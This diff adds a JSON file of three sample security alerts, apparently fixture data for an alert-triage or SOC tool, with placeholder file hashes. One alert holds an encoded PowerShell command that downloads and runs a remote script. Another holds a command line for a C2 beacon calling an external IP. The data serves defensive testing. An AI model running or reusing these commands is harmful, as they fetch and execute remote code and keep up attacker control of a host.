@@ -1,0 +1,41 @@
+[
+  {
+    "alert_id": "ALT-2026-001",
+    "timestamp": "2026-11-30T20:01:14Z",
+    "severity": "HIGH",
+    "title": "Tor Exit Node Brute-Force and Encoded PowerShell Execution",
+    "hostname": "FINANCE-PC-04",
+    "source_ip": "185.220.101.4",
+    "destination_ip": "10.20.4.18",
+    "file_hash": "e99a18c428cb38d5f260853678922e03",
+    "process_name": "powershell.exe",
+    "process_command": "powershell.exe -NoP -NonI -W Hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA4ADUALgAyADIAMAAuADEAMAAxAC4ANAAvAHAAYQB5AGwAbwBhAGQALgBwAHMAMQAnACkA",
+    "description": "47 failed RDP authentication attempts from 185.220.101.4 followed by successful logon and encoded PowerShell loader execution."
+  },
+  {
+    "alert_id": "ALT-2026-002",
+    "timestamp": "2026-11-30T20:08:42Z",
+    "severity": "HIGH",
+    "title": "Suspected Cobalt Strike C2 Beaconing",
+    "hostname": "DEV-WORKSTATION-02",
+    "source_ip": "10.30.12.45",
+    "destination_ip": "45.155.205.233",
+    "file_hash": "5d41402abc4b2a76b9719d911017c592",
+    "process_name": "update_daemon",
+    "process_command": "/tmp/.cache/update_daemon --beacon-interval 60 --c2 45.155.205.233:443",
+    "description": "Periodic outbound HTTPS beaconing every 60 seconds from unverified binary in /tmp/.cache to external IP 45.155.205.233."
+  },
+  {
+    "alert_id": "ALT-2026-003",
+    "timestamp": "2026-11-30T20:12:05Z",
+    "severity": "LOW",
+    "title": "Internal Network Port Scan Detected",
+    "hostname": "LAB-VM-01",
+    "source_ip": "10.0.14.22",
+    "destination_ip": "10.0.14.99",
+    "file_hash": "d41d8cd98f00b204e9800998ecf8427e",
+    "process_name": "nmap",
+    "process_command": "nmap -sV -p 22,80,443 10.0.14.99",
+    "description": "TCP SYN and service version scan targeting LAB-VM-01 from internal host 10.0.14.22."
+  }
+]
